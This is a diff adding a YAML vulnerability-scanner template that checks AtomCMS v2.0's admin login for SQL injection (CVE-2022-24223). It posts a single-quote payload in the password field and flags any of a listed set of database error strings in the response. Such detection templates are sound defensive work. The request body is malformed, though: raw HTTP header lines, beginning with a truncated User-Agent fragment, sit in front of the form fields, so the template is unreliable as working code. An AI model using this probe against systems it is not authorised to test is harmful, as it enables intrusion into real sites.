@@ -1,0 +1,100 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2770
+CVEId: CVE-2022-24223
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Atom.CMS/admin/login.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      Firefox/91.0
+      Accept:
+      text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,/;q=0.8
+      Accept-Language: it,en-US;q=0.7,en;q=0.3
+      Accept-Encoding: gzip, deflate
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 35
+      Origin: http://127.0.0.1
+      Connection: keep-alive
+      Referer: http://127.0.0.1/Atom.CMS/admin/login.php
+      Cookie: PHPSESSID=tqfebdu4kn9qj7g6qpa91j9859
+      Upgrade-Insecure-Requests: 1
+      Sec-Fetch-Dest: document
+      Sec-Fetch-Mode: navigate
+      Sec-Fetch-Site: same-origin
+      Sec-Fetch-User: ?1
+      email=test%40test.com&password=1234'
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: AtomCMS v2.0 sql注入(CVE-2022-24223)
+    Description: |-
+      http://127.0.0.1/Atom.CMS/admin/login.php
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: AtomCMS v2.0 sql注入(CVE-2022-24223)
+  en:
+    Name: AtomCMS SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: AtomCMS
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2022-24223
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
